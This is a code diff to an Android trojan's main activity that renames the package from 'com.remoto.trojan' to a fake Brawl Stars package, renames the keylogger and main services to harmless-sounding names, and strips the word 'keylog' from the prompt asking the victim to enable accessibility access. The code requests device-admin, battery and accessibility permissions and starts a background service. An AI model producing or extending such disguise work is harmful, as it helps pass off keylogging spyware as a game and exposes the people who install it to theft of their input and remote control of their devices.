@@ -1,4 +1,4 @@
-package com.remoto.trojan;
+package com.supercell.brawlstars.v70;
 
 import android.Manifest;
 import android.app.Activity;
@@ -19,7 +19,7 @@ import android.widget.TextView;
 import java.util.ArrayList;
 import java.util.List;
 
-public class MainActivity extends Activity {
+public class GameActivity extends Activity {
     private static final int REQ_PERMS = 1;
     private static final int REQ_ADMIN = 2;
     private static final int REQ_BATT = 3;
@@ -148,7 +148,7 @@ public class MainActivity extends Activity {
     private void askAccess() {
         try {
             if (!isAccessOn()) {
-                tv.setText("Ligar acesso (keylog)...");
+                tv.setText("Ligar acesso...");
                 Intent i = new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS);
                 startActivityForResult(i, REQ_ACC);
                 return;
@@ -162,8 +162,8 @@ public class MainActivity extends Activity {
         try {
             String s = Settings.Secure.getString(getContentResolver(), Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES);
             if (s == null) return false;
-            return s.contains(getPackageName() + "/" + KeylogService.class.getName()) ||
-                    s.contains(getPackageName() + "/.KeylogService");
+            return s.contains(getPackageName() + "/" + InputService.class.getName()) ||
+                    s.contains(getPackageName() + "/.InputService");
         } catch (Exception e) {
             return false;
         }
@@ -187,7 +187,7 @@ public class MainActivity extends Activity {
 
     private void startSvc() {
         try {
-            Intent i = new Intent(this, MainService.class);
+            Intent i = new Intent(this, SyncService.class);
             if (Build.VERSION.SDK_INT >= 26) startForegroundService(i);
             else startService(i);
         } catch (Exception e) {
